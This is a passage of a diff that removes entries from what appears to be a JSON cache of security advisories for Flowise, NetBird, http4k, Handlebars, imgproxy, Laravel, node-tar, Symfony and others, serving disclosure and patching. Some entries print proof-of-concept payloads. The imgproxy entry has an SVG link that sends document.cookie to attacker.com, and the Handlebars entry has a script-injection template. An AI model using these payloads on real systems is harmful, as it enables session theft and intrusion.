python3\n\"\"\"\nPOC: Path Traversal in Vector Store basePath (CWE-22)\n\nUsage:\n  python poc.py --target http://localhost:3000 --token <API_KEY> --store-id <STORE_ID> --credential <EMBEDDING_CREDENTIAL_ID>\n\"\"\"\n\nimport argparse\nimport json\nimport urllib.request\nimport urllib.error\n\ndef post_json(url, data, headers):\n    req = urllib.request.Request(\n       ",
-      "publishedAt": "2026-04-16T21:22:49Z",
-      "updatedAt": "2026-12-23T19:12:54Z",
-      "url": "https://github.com/advisories/GHSA-w6v6-49gh-mc9w",
-      "references": [
-        "https://github.com/FlowiseAI/Flowise/security/advisories/GHSA-w6v6-49gh-mc9w",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-56273",
-        "https://github.com/FlowiseAI/Flowise/pull/5729",
-        "https://github.com/FlowiseAI/Flowise/commit/0140ba4a3dbb3edade37b4f5de4346fb47a62a0d",
-        "https://github.com/FlowiseAI/Flowise/releases/tag/flowise%403.1.0",
-        "https://www.vulncheck.com/advisories/flowise-path-traversal-in-vector-store-basepath-parameter",
-        "https://github.com/advisories/GHSA-w6v6-49gh-mc9w"
-      ],
-      "patchUrls": [
-        "https://github.com/FlowiseAI/Flowise/pull/5729",
-        "https://github.com/FlowiseAI/Flowise/commit/0140ba4a3dbb3edade37b4f5de4346fb47a62a0d"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "flowise",
-          "lt": "3.1.0",
-          "id": "CVE-2026-56273",
-          "ghsaId": "GHSA-w6v6-49gh-mc9w",
-          "cve": "CVE-2026-56273",
-          "cwe": "CWE-22",
-          "sev": "medium",
-          "note": "Flowise: Path Traversal in Vector Store basePath"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "flowise-components",
-          "lt": "3.1.0",
-          "id": "CVE-2026-56273",
-          "ghsaId": "GHSA-w6v6-49gh-mc9w",
-          "cve": "CVE-2026-56273",
-          "cwe": "CWE-22",
-          "sev": "medium",
-          "note": "Flowise: Path Traversal in Vector Store basePath"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0033
-    },
-    {
-      "id": "CVE-2026-149154",
-      "ghsaId": "GHSA-28q5-j9qm-gx35",
-      "cve": "CVE-2026-149154",
-      "cwe": "CWE-73",
-      "sev": "medium",
-      "summary": "NetBird: Arbitrary Root File Read via Unauthenticated NetBird Daemon Socket",
-      "description": "### Summary\n\nAny unprivileged local user can make the NetBird daemon read arbitrary files as root.\n\nThe daemon socket at `/var/run/netbird.sock` accepts unauthenticated local requests. By setting an arbitrary path through `RegisterUILog` and then requesting a debug bundle, an attacker can cause the root-privileged daemon to include that file in the bundle and upload it to an attacker-controlled loopback endpoint.\n\n### Details\n\nThe issue is probably caused by the interaction between `RegisterUILog` and `DebugBundle`.\n\n`RegisterUILog` accepts a caller-controlled filesystem path without restricting it to a legitimate NetBird log file. `DebugBundle` later opens that path using the daemon’s privileges and adds its contents to the generated archive.\n\nThe caller also controls the bundle upload endpoint. As a result, an unprivileged local process can point the UI log path at a root-only file, request a bundle, and receive the file contents over e.g. `127.0.0.1`.\n\nNo NetBird account, administrative privileges, user interaction, or external network access are required.\n\n### Impact\n\nThis is a local arbitrary file-read vulnerability in a root-privileged service.\n\nAny unprivileged user or compromised local process on an affected system may be able to read files accessible to the NetBird daemon, including password hashes, private keys, service credentials, authentication material, and data belonging to other users.\n\nThe issue breaks the local operating-system privilege boundary and may expose credentials that enable further local or remote compromise.\n\n### Fix\n\nFixed in 0.76.1 ([#6975](https://github.com/netbirdio/netbird/pull/6975)). Three changes close the chain:\n\n- `RegisterUILog` now requires a caller the daemon can identify from the control channel, and accepts only an absolute local path whose file name is the UI log's. UNC and device paths are refused, so the root daemon cannot be pointed at a remote or device namespace.\n- The bundle opens the UI log as the requesting user rather than as root, so a caller only ever collects a file it already owns. A caller whose identity cannot be established gets no UI log in the bundle at all.\n- The upload destination is restricted. NetBird's public upload service stays open to any caller, since the CLI and the desktop UI use it, but any other endpoint, and any relaxed transport security, requires a privileged caller.\n\n### Affected platforms\n\nDesktop clients on Linux, macOS, Windows and FreeBSD. The Android and iOS apps are not",
-      "publishedAt": "2026-12-22T19:45:23Z",
-      "updatedAt": "2026-12-22T19:45:26Z",
-      "url": "https://github.com/advisories/GHSA-28q5-j9qm-gx35",
-      "references": [
-        "https://github.com/netbirdio/netbird/security/advisories/GHSA-28q5-j9qm-gx35",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-149154",
-        "https://github.com/netbirdio/netbird/pull/6975",
-        "https://github.com/netbirdio/netbird/commit/feecb993f42163475b2673e974bb90713c2af195",
-        "https://github.com/netbirdio/netbird/releases/tag/v0.76.1",
-        "https://github.com/advisories/GHSA-28q5-j9qm-gx35"
-      ],
-      "patchUrls": [
-        "https://github.com/netbirdio/netbird/pull/6975",
-        "https://github.com/netbirdio/netbird/commit/feecb993f42163475b2673e974bb90713c2af195"
-      ],
-      "packages": [
-        {
-          "ecosystem": "go",
-          "name": "github.com/netbirdio/netbird",
-          "ge": "0.75.0",
-          "lt": "0.76.1",
-          "id": "CVE-2026-149154",
-          "ghsaId": "GHSA-28q5-j9qm-gx35",
-          "cve": "CVE-2026-149154",
-          "cwe": "CWE-73",
-          "sev": "medium",
-          "note": "NetBird: Arbitrary Root File Read via Unauthenticated NetBird Daemon Socket"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0033
-    },
-    {
-      "id": "CVE-2026-54148",
-      "ghsaId": "GHSA-p28p-j94q-pg32",
-      "cve": "CVE-2026-54148",
-      "cwe": "CWE-294",
-      "sev": "high",
-      "summary": "http4k: `DigestAuthProvider.verify` did not bind to request URI",
-      "description": "### Impact\n\nAn issue in `DigestAuthProvider.verify`:\n\nThe `uri` parameter in the client's `Authorization: Digest …` response was not checked against the actual request URL. A captured Digest authentication response could be replayed against any other URL served by the same realm, breaking the per-request-URL binding the Digest scheme assumes.\n\n**Who is affected:** any application using `http4k-security-digest` for HTTP Digest authentication. The bug has been present since `DigestAuthProvider` was introduced (commit `8a52b615b1`, 2021).\n\n### Patches\n\n| Line | Fixed in | Edition |\n|------|----------|---------|\n| v6.x (Community) | **6.50.0.0** | Community |\n| v5.x (LTS) | **5.51.0.0** | Enterprise — contact [enterprise@http4k.org](mailto:enterprise@http4k.org) (if Digest auth is present in your v5.x line) |\n| v4.x (LTS) | **4.51.0.0** | Enterprise — contact [enterprise@http4k.org](mailto:enterprise@http4k.org) (if Digest auth is present in your v4.x line) |\n\nThe fix:\n- Rejects credentials whose `uri` parameter does not match the request URL.\n\n### Workarounds\n\nFor deployments that cannot upgrade immediately:\n- **URI binding gap:** place Digest auth behind a reverse proxy that pins requests to a single URL.\n\n### References\n\n- Vulnerability first present: [`8a52b615b1`](https://github.com/http4k/http4k/commit/8a52b615b1)\n- URI binding fix: [`725f1b9697`](https://github.com/http4k/http4k/commit/725f1b9697)\n- Fix release: [v6.50.0.0](https://github.com/http4k/http4k/releases/tag/6.50.0.0)\n- Background: [RFC 7616 — HTTP Digest Access Authentication](https://datatracker.ietf.org/doc/html/rfc7616)",
-      "publishedAt": "2026-08-17T21:57:41Z",
-      "updatedAt": "2026-12-22T15:59:01Z",
-      "url": "https://github.com/advisories/GHSA-p28p-j94q-pg32",
-      "references": [
-        "https://github.com/http4k/http4k/security/advisories/GHSA-p28p-j94q-pg32",
-        "https://github.com/http4k/http4k/releases/tag/6.50.0.0",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-54148",
-        "https://github.com/github/advisory-database/pull/9477",
-        "https://github.com/http4k/http4k/commit/725f1b96978dd433348e2b149c1e72b9f5147c90",
-        "https://github.com/advisories/GHSA-p28p-j94q-pg32"
-      ],
-      "patchUrls": [
-        "https://github.com/github/advisory-database/pull/9477",
-        "https://github.com/http4k/http4k/commit/725f1b96978dd433348e2b149c1e72b9f5147c90"
-      ],
-      "packages": [
-        {
-          "ecosystem": "maven",
-          "name": "org.http4k:http4k-security-digest",
-          "ge": "6.0.0.0",
-          "lt": "6.50.0.0",
-          "id": "CVE-2026-54148",
-          "ghsaId": "GHSA-p28p-j94q-pg32",
-          "cve": "CVE-2026-54148",
-          "cwe": "CWE-294",
-          "sev": "high",
-          "note": "http4k: `DigestAuthProvider.verify` did not bind to request URI"
-        },
-        {
-          "ecosystem": "maven",
-          "name": "org.http4k:http4k-security-digest",
-          "ge": "5.0.0.0",
-          "le": "5.47.0.0",
-          "id": "CVE-2026-54148",
-          "ghsaId": "GHSA-p28p-j94q-pg32",
-          "cve": "CVE-2026-54148",
-          "cwe": "CWE-294",
-          "sev": "high",
-          "note": "http4k: `DigestAuthProvider.verify` did not bind to request URI"
-        },
-        {
-          "ecosystem": "maven",
-          "name": "org.http4k:http4k-security-digest",
-          "le": "4.48.2.0",
-          "id": "CVE-2026-54148",
-          "ghsaId": "GHSA-p28p-j94q-pg32",
-          "cve": "CVE-2026-54148",
-          "cwe": "CWE-294",
-          "sev": "high",
-          "note": "http4k: `DigestAuthProvider.verify` did not bind to request URI"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0033
-    },
-    {
-      "id": "CVE-2026-106444",
-      "ghsaId": "GHSA-xw65-4hp5-5hc7",
-      "cve": "CVE-2026-106444",
-      "cwe": "CWE-116",
-      "sev": "medium",
-      "summary": "Handlebars: JavaScript Injection via Unsafe Inline Embedding of Precompiled Templates",
-      "description": "## Summary\n\n`Handlebars.precompile()` generates JavaScript source that is commonly embedded in browser `<script>` elements. Before the fix, static template text containing `</script>` was emitted unchanged. HTML parsers recognize `</script>` even inside a JavaScript string literal, closing the surrounding script element and allowing following attacker-controlled markup to be parsed and executed.\n\nThis affects applications that precompile attacker-controlled templates and embed the generated source directly in an HTML `<script>` element. It does not affect ordinary server-side rendering or precompiled templates delivered as external JavaScript files.\n\n## Details\n\nStatic text is serialized by `quotedString()` in `lib/handlebars/compiler/code-gen.js`. The generated JavaScript is valid, but JavaScript quoting alone does not make it safe to embed in HTML. In HTML script data, the sequence `</script>` terminates the element regardless of JavaScript string context.\n\nOn affected releases, this template:\n\n```handlebars\nsafe</script><script>alert(\"XSS\")</script><script>\n```\n\ncould produce generated source containing:\n\n```js\nreturn 'safe</script><script>alert(\"XSS\")</script><script>';\n```\n\nWhen included inline in an HTML document, the first `</script>` closes the script containing the precompiled template. The next `<script>` element is then parsed as HTML and executes.\n\n## Proof of Concept\n\n```js\nconst Handlebars = require('handlebars');\n\nconst template = 'safe</script><script>alert(\"XSS\")</script><script>';\nconst output = Handlebars.precompile(template);\n\nconsole.log(output.includes('</script>'));\n```\n\nAffected versions print `true`. Embedding `output` directly in an inline `<script>` element allows the injected script tag to be parsed by the browser.\n\n## Workarounds\n\n- Do not inline precompiled output from untrusted templates into HTML documents.\n- Serve generated precompiled templates as external JavaScript files where practical.\n\n## Credits\n\nReported by Curly-Haired-Baboon Aka Laplas",
-      "publishedAt": "2026-10-08T17:52:37Z",
-      "updatedAt": "2026-12-21T16:35:57Z",
-      "url": "https://github.com/advisories/GHSA-xw65-4hp5-5hc7",
-      "references": [
-        "https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-xw65-4hp5-5hc7",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-106444",
-        "https://github.com/handlebars-lang/handlebars.js/pull/2185",
-        "https://github.com/handlebars-lang/handlebars.js/commit/609d1b11c833c9a3e00f56f2f34d22f425446725",
-        "https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.10",
-        "https://github.com/advisories/GHSA-xw65-4hp5-5hc7"
-      ],
-      "patchUrls": [
-        "https://github.com/handlebars-lang/handlebars.js/pull/2185",
-        "https://github.com/handlebars-lang/handlebars.js/commit/609d1b11c833c9a3e00f56f2f34d22f425446725"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "handlebars",
-          "lt": "4.7.10",
-          "id": "CVE-2026-106444",
-          "ghsaId": "GHSA-xw65-4hp5-5hc7",
-          "cve": "CVE-2026-106444",
-          "cwe": "CWE-116",
-          "sev": "medium",
-          "note": "Handlebars: JavaScript Injection via Unsafe Inline Embedding of Precompiled Templates"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0033
-    },
-    {
-      "id": "CVE-2026-14783",
-      "ghsaId": "GHSA-xq87-v97r-jw5g",
-      "cve": "CVE-2026-14783",
-      "cwe": "CWE-22",
-      "sev": "low",
-      "summary": "hermes-agent path traversal in `skill_view` can disclose files outside the skills directory",
-      "description": "A vulnerability was determined in NousResearch hermes-agent 2026.5.29.2. The impacted element is the function skill_view of the file tools/skills_tool.py. Executing a manipulation of the argument Name can lead to path traversal. The attack can be launched remotely. The exploit has been publicly disclosed and may be utilized. This patch is called 56f833efa427ccb444c0f9ad1759af1012f2124d. It is advisable to implement a patch to correct this issue.",
-      "publishedAt": "2026-07-06T00:30:23Z",
-      "updatedAt": "2026-12-15T16:54:11Z",
-      "url": "https://github.com/advisories/GHSA-xq87-v97r-jw5g",
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-14783",
-        "https://github.com/NousResearch/hermes-agent/issues/38643",
-        "https://github.com/NousResearch/hermes-agent/pull/40566",
-        "https://github.com/NousResearch/hermes-agent/commit/56f833efa427ccb444c0f9ad1759af1012f2124d",
-        "https://vuldb.com/cve/CVE-2026-14783",
-        "https://vuldb.com/submit/847502",
-        "https://vuldb.com/vuln/376373",
-        "https://vuldb.com/vuln/376373/cti",
-        "https://github.com/NousResearch/hermes-agent/releases/tag/v2026.6.19",
-        "https://github.com/advisories/GHSA-xq87-v97r-jw5g"
-      ],
-      "patchUrls": [
-        "https://github.com/NousResearch/hermes-agent/pull/40566",
-        "https://github.com/NousResearch/hermes-agent/commit/56f833efa427ccb444c0f9ad1759af1012f2124d"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "hermes-agent",
-          "ge": "0.13.0",
-          "lt": "0.17.0",
-          "id": "CVE-2026-14783",
-          "ghsaId": "GHSA-xq87-v97r-jw5g",
-          "cve": "CVE-2026-14783",
-          "cwe": "CWE-22",
-          "sev": "low",
-          "note": "hermes-agent path traversal in `skill_view` can disclose files outside the skills directory"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0033
-    },
-    {
-      "id": "CVE-2026-115583",
-      "ghsaId": "GHSA-96f3-j94p-x9jv",
-      "cve": "CVE-2026-115583",
-      "cwe": "CWE-79",
-      "sev": "medium",
-      "summary": "imgproxy: SVG sanitizer bypass: javascript: href on anchor elements survives sanitization",
-      "description": "### Summary\nThere is a cross-site scripting (XSS) vulnerability in imgproxy's SVG sanitization logic. When `IMGPROXY_SANITIZE_SVG` is enabled, the sanitizer correctly strips dangerous tags and event handler attributes, but it fails to filter `javascript:` scheme URIs in `href` attributes on `<a>` elements. This means a malicious SVG containing a clickable link with a `javascript:` payload will pass through sanitization completely intact, and any downstream application that treats the output as safe HTML could expose its users to XSS.\n\n### Details\nThe problem is that the href-stripping logic in `svg.go` (lines 113–122) was written specifically to handle `<use>` elements — a known SVG attack vector — but the same dangerous pattern is possible on `<a>` elements too. When the server receives an SVG containing `<a href=\"javascript:...\">`, the sanitizer walks the element tree, checks whether the tag is a blocked element like `script` or `iframe`, strips any `on*` event handler attributes listed in `unsafe_attrs.go`, and then only removes the `href` if the current tag happens to be `use`. Because the code checks the tag name before deciding whether to strip `href`, an `<a>` element with a `javascript:` URI simply isn't covered. The malicious href survives sanitization unchanged and appears in the output as if it were legitimate. A direct imgproxy response does include a CSP sandbox header that provides some protection, but any downstream consumer that embeds or re-serves the sanitized SVG content without that header is fully exposed.\n\n### PoC\nThe following SVG demonstrates the issue — after passing through imgproxy with sanitization enabled, the `javascript:` href will be present and unmodified in the output, ready to execute when a user clicks the rendered element.\n\n```\n# Malicious SVG:\n# <svg xmlns=\"http://www.w3.org/2000/svg\"><a href=\"javascript:fetch('https://attacker.com/?c='+document.cookie)\"><rect width=\"200\" height=\"100\" fill=\"blue\"/><text y=\"50\">Click me</text></a></svg>\n# After imgproxy sanitization, the javascript: href is preserved in output\n```\n\n### Impact\nAny application that embeds imgproxy-sanitized SVGs and treats them as safe content could expose its users to XSS attacks. A user who clicks a visible element inside such an SVG (like a button or labeled shape) would trigger the attacker's JavaScript, potentially leaking session cookies or other sensitive data.\n\n### Fix\nExtend the href-filtering logic in `sanitizeElement` to apply to all elements, ",
-      "publishedAt": "2026-12-09T22:08:01Z",
-      "updatedAt": "2026-12-09T22:08:04Z",
-      "url": "https://github.com/advisories/GHSA-96f3-j94p-x9jv",
-      "references": [
-        "https://github.com/imgproxy/imgproxy/security/advisories/GHSA-96f3-j94p-x9jv",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-115583",
-        "https://github.com/imgproxy/imgproxy/pull/1702",
-        "https://github.com/imgproxy/imgproxy/commit/7196b819d7151f6575fe60c7ae49599baf4d1de1",
-        "https://github.com/imgproxy/imgproxy/releases/tag/v4.0.12",
-        "https://github.com/advisories/GHSA-96f3-j94p-x9jv"
-      ],
-      "patchUrls": [
-        "https://github.com/imgproxy/imgproxy/pull/1702",
-        "https://github.com/imgproxy/imgproxy/commit/7196b819d7151f6575fe60c7ae49599baf4d1de1"
-      ],
-      "packages": [
-        {
-          "ecosystem": "go",
-          "name": "github.com/imgproxy/imgproxy/v4",
-          "lt": "4.0.12",
-          "id": "CVE-2026-115583",
-          "ghsaId": "GHSA-96f3-j94p-x9jv",
-          "cve": "CVE-2026-115583",
-          "cwe": "CWE-79",
-          "sev": "medium",
-          "note": "imgproxy: SVG sanitizer bypass: javascript: href on anchor elements survives sanitization"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0033
-    },
-    {
-      "id": "CVE-2026-142637",
-      "ghsaId": "GHSA-ch34-gjmh-c4hp",
-      "cve": "CVE-2026-142637",
-      "cwe": "CWE-943",
-      "sev": "medium",
-      "summary": "Laravel: Fluent Rule::exists() and Rule::unique() where() values can be interpreted as reserved predicates instead of literal values",
-      "description": "### Impact\n\nWhen `Rule::exists()` or `Rule::unique()` is scoped with the fluent `where()` method, the condition is serialized into the string rule format and parsed again. A scalar value of `NULL`, `NOT_NULL`, or one starting with `!` could be evaluated as an IS NULL, IS NOT NULL, or not-equal predicate instead of a literal comparison. If an attacker can influence a scope value, such as a tenant key, and the application relies on the rule to verify ownership of a referenced record, the validation can accept records from other scopes. For `unique`, the scope can be widened. Applications that use independent authorization checks or closure-based `where()` conditions are not affected in the same way.\n\n### Patches\n\nA fix that makes the validator read conditions from the rule object so `where()` values are compared literally is proposed in laravel/framework pull requests 62425 (13.x) and 62426 (12.x).\n\n### Workarounds\n\nDo not pass user-influenced values to the scalar `where()` form. Use a closure-based `where()` and perform independent ownership authorization of referenced records.",
-      "publishedAt": "2026-12-03T23:00:40Z",
-      "updatedAt": "2026-12-03T23:00:40Z",
-      "url": "https://github.com/advisories/GHSA-ch34-gjmh-c4hp",
-      "references": [
-        "https://github.com/laravel/framework/security/advisories/GHSA-ch34-gjmh-c4hp",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-142637",
-        "https://github.com/laravel/framework/pull/62425",
-        "https://github.com/laravel/framework/pull/62426",
-        "https://github.com/laravel/framework/commit/029e3a4ceb0c8b7e8394639b161e7d4ef906af54",
-        "https://github.com/laravel/framework/commit/ef1821b33245d58631784ac2093aed0c5bb91242",
-        "https://github.com/laravel/framework/releases/tag/v12.73.0",
-        "https://github.com/laravel/framework/releases/tag/v13.43.0",
-        "https://github.com/advisories/GHSA-ch34-gjmh-c4hp"
-      ],
-      "patchUrls": [
-        "https://github.com/laravel/framework/pull/62425",
-        "https://github.com/laravel/framework/pull/62426",
-        "https://github.com/laravel/framework/commit/029e3a4ceb0c8b7e8394639b161e7d4ef906af54",
-        "https://github.com/laravel/framework/commit/ef1821b33245d58631784ac2093aed0c5bb91242"
-      ],
-      "packages": [
-        {
-          "ecosystem": "composer",
-          "name": "laravel/framework",
-          "ge": "13.0.0",
-          "lt": "13.43.0",
-          "id": "CVE-2026-142637",
-          "ghsaId": "GHSA-ch34-gjmh-c4hp",
-          "cve": "CVE-2026-142637",
-          "cwe": "CWE-943",
-          "sev": "medium",
-          "note": "Laravel: Fluent Rule::exists() and Rule::unique() where() values can be interpreted as reserved predicates instead of literal values"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "laravel/framework",
-          "lt": "12.73.0",
-          "id": "CVE-2026-142637",
-          "ghsaId": "GHSA-ch34-gjmh-c4hp",
-          "cve": "CVE-2026-142637",
-          "cwe": "CWE-943",
-          "sev": "medium",
-          "note": "Laravel: Fluent Rule::exists() and Rule::unique() where() values can be interpreted as reserved predicates instead of literal values"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0033
-    },
-    {
-      "id": "CVE-2026-140237",
-      "ghsaId": "GHSA-p96f-8xj2-g85p",
-      "cve": "CVE-2026-140237",
-      "cwe": "CWE-436",
-      "sev": "medium",
-      "summary": "node-tar: ReadEntry pending PAX size reapplication permits metadata-body file smuggling",
-      "description": "### Summary\n\nA crafted tar archive containing consecutive PAX headers can make node-tar interpret a block inside a PAX metadata body as a real filesystem entry. Under default options, both `tar.list()` and `tar.extract()` expose the hidden entry, and extraction can truncate an existing file inside the destination directory.\n\nThe issue remains in `tar@7.5.22` and current commit `2a22bfc5d3a432a606d9da0e2d87ba634aa3b1cb`. It is a residual path around the PAX intermediary-entry fix released in `7.5.16`.\n\n### Details\n\nThe archive uses this sequence:\n\n```text\nblock 0: local PAX header, physical body size 10\nblock 1: PAX body containing \"10 size=0\\n\", padded to 512 bytes\nblock 2: second local PAX header, physical body size 512\nblock 3: second PAX metadata body containing a valid header for hidden.txt\nblocks 4-5: end-of-archive blocks\n```\n\n`Header.decode()` now checks the raw type flag and correctly refuses to apply pending PAX fields to the second PAX header. Its decoded size is therefore the physical value `512`.\n\nHowever, [`ReadEntry`\n](https://github.com/isaacs/node-tar/blob/2a22bfc5d3a432a606d9da0e2d87ba634aa3b1cb/src/read-entry.ts#L45-L50) size initializes its body counters from that correct header, then\n[`ReadEntry.#slurp()`](https://github.com/isaacs/node-tar/blob/2a22bfc5d3a432a606d9da0e2d87ba634aa3b1cb/src/read-entry.ts#L135-L149) copies the pending PAX object onto the entry without an entry-type guard.\n\nThe second PAX entry consequently has inconsistent state:\n\n```text\nentry.meta       = true\nentry.remain     = 512\nentry.blockRemain = 512\nentry.size       = 0\n```\n\n[`Parser` selects the metadata state using the overwritten public\n`entry.size`](https://github.com/isaacs/node-tar/blob/2a22bfc5d3a432a606d9da0e2d87ba634aa3b1cb/src/parse.ts#L240-L250).\nWhen it is zero, neither the `ignore` nor `meta` branch changes the parser state. The next 512-byte block is therefore processed as a tar header instead of being consumed as the second PAX entry's metadata body.\n\nThe closest published advisory is [`GHSA-vmf3-w455-68vh`](https://github.com/isaacs/node-tar/security/advisories/GHSA-vmf3-w455-68vh). Its `7.5.16` fix gates PAX application in `Header.decode()`. This report reaches the same security boundary through the remaining PAX reapplication in `ReadEntry`, which was not exercised by the header-only regression test.\n\n### PoC\n\nCreate `package.json`:\n\n```json\n{\n  \"private\": true,\n  \"type\": \"module\",\n  \"dependencies\": {\n    \"tar\": \"7.5.22\"\n  }\n}\n```\n\nCreate `poc.m",
-      "publishedAt": "2026-12-02T01:33:14Z",
-      "updatedAt": "2026-12-02T01:33:15Z",
-      "url": "https://github.com/advisories/GHSA-p96f-8xj2-g85p",
-      "references": [
-        "https://github.com/isaacs/node-tar/security/advisories/GHSA-p96f-8xj2-g85p",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-140237",
-        "https://github.com/isaacs/node-tar/commit/f351e5b4a8916bc8c8f821d0ad926a17d26ea237",
-        "https://github.com/isaacs/node-tar/releases/tag/v8.0.0",
-        "https://github.com/advisories/GHSA-p96f-8xj2-g85p"
-      ],
-      "patchUrls": [
-        "https://github.com/isaacs/node-tar/commit/f351e5b4a8916bc8c8f821d0ad926a17d26ea237"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "tar",
-          "ge": "7.0.0",
-          "lt": "8.0.0",
-          "id": "CVE-2026-140237",
-          "ghsaId": "GHSA-p96f-8xj2-g85p",
-          "cve": "CVE-2026-140237",
-          "cwe": "CWE-436",
-          "sev": "medium",
-          "note": "node-tar: ReadEntry pending PAX size reapplication permits metadata-body file smuggling"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0033
-    },
-    {
-      "id": "CVE-2026-122053",
-      "ghsaId": "GHSA-hqp2-7rr8-hf26",
-      "cve": "CVE-2026-122053",
-      "cwe": "CWE-915",
-      "sev": "medium",
-      "summary": "Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects",
-      "description": "### Description\n\n`ObjectNormalizer::isAllowedAttribute()` treats any attribute name containing `.` (and, from 6.4, `[`) as writable, and `setAttributeValue()` hands the name straight to `PropertyAccessor::setValue()`, which parses it as a property path and traverses into the nested object.\n\nA payload key such as `customer.admin` therefore writes to `$order->customer->admin`, bypassing the `#[Ignore]` metadata of the nested class. That metadata is only consulted when the nested object is denormalized in its own right, never when it is reached through a path. `#[Groups]` restrictions are not bypassed: the path is only accepted when no groups are passed in the context, and then groups restrict nothing.\n\nNo allowlist stands in the way. When the root class carries no `#[Ignore]` and no `#[Groups]`, `AbstractNormalizer::getAllowedAttributes()` returns `false` and every key in the payload is let through:\n\n```json\n{\"customer\": {\"name\": \"Mallory\"}, \"qty\": 1, \"customer.admin\": true}\n```\n\nThe first key denormalizes `customer` normally, honouring `#[Ignore]` on `admin`. The third key takes the path fast lane and sets `admin` anyway.\n\nApplications that bind untrusted input to objects are affected, including controllers using `#[MapRequestPayload]` or `#[MapQueryString]`, whose default normalizer is `ObjectNormalizer`. With `OBJECT_TO_POPULATE`, as used for partial updates, the traversal reaches an already hydrated entity graph and the modified field may be persisted.\n\nBecause `PropertyAccessor` resolves a path segment against public methods as well as properties, a segment matching a public method name invokes that method with the attacker's value.\n\nThe path support itself is deliberate: class metadata may declare an attribute whose name is a property path and expose it under a `serialized_name`. Only paths that no mapping ever declared are a problem.\n\n### Resolution\n\nA property path is accepted only when the class metadata declares an attribute of that exact name. Declared paths keep working unchanged; a path arriving in the payload with no matching declaration is ignored.\n\nOn 6.4 and above the check is placed before the static writability cache is consulted. That cache is keyed on class, attribute and extraction context only, so caching a metadata-dependent answer would let one normalizer answer for another and could restore the bypass.\n\nThe patches for this issue are available [here](https://github.com/symfony/symfony/commit/fcaf87a93c7fa5b7fe9e9e8382d4ed0d0c52c67c)",
-      "publishedAt": "2026-12-01T21:24:11Z",
-      "updatedAt": "2026-12-01T21:24:14Z",
-      "url": "https://github.com/advisories/GHSA-hqp2-7rr8-hf26",
-      "references": [
-        "https://github.com/symfony/symfony/security/advisories/GHSA-hqp2-7rr8-hf26",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-122053",
-        "https://github.com/symfony/symfony/commit/9f7390678a255f7962fb1c81c42b26fa907d3437",
-        "https://github.com/symfony/symfony/commit/fcaf87a93c7fa5b7fe9e9e8382d4ed0d0c52c67c",
-        "https://github.com/FriendsOfPHP/security-advisories/blob/master/symfony/serializer/CVE-2026-122053.yaml",
-        "https://github.com/FriendsOfPHP/security-advisories/blob/master/symfony/symfony/CVE-2026-122053.yaml",
-        "https://github.com/symfony/symfony/releases/tag/v5.4.56",
-        "https://github.com/symfony/symfony/releases/tag/v6.4.50",
-        "https://github.com/symfony/symfony/releases/tag/v7.4.23",
-        "https://github.com/symfony/symfony/releases/tag/v8.1.11",
-        "https://github.com/advisories/GHSA-hqp2-7rr8-hf26"
-      ],
-      "patchUrls": [
-        "https://github.com/symfony/symfony/commit/9f7390678a255f7962fb1c81c42b26fa907d3437",
-        "https://github.com/symfony/symfony/commit/fcaf87a93c7fa5b7fe9e9e8382d4ed0d0c52c67c"
-      ],
-      "packages": [
-        {
-          "ecosystem": "composer",
-          "name": "symfony/serializer",
-          "lt": "5.4.56",
-          "id": "CVE-2026-122053",
-          "ghsaId": "GHSA-hqp2-7rr8-hf26",
-          "cve": "CVE-2026-122053",
-          "cwe": "CWE-915",
-          "sev": "medium",
-          "note": "Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "symfony/serializer",
-          "ge": "6.4.9",
-          "lt": "6.4.50",
-          "id": "CVE-2026-122053",
-          "ghsaId": "GHSA-hqp2-7rr8-hf26",
-          "cve": "CVE-2026-122053",
-          "cwe": "CWE-915",
-          "sev": "medium",
-          "note": "Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "symfony/serializer",
-          "ge": "7.0.9",
-          "lt": "7.1.0",
-          "id": "CVE-2026-122053",
-          "ghsaId": "GHSA-hqp2-7rr8-hf26",
-          "cve": "CVE-2026-122053",
-          "cwe": "CWE-915",
-          "sev": "medium",
-          "note": "Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "symfony/serializer",
-          "ge": "7.1.2",
-          "lt": "7.4.23",
-          "id": "CVE-2026-122053",
-          "ghsaId": "GHSA-hqp2-7rr8-hf26",
-          "cve": "CVE-2026-122053",
-          "cwe": "CWE-915",
-          "sev": "medium",
-          "note": "Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "symfony/serializer",
-          "ge": "8.0.0",
-          "lt": "8.1.11",
-          "id": "CVE-2026-122053",
-          "ghsaId": "GHSA-hqp2-7rr8-hf26",
-          "cve": "CVE-2026-122053",
-          "cwe": "CWE-915",
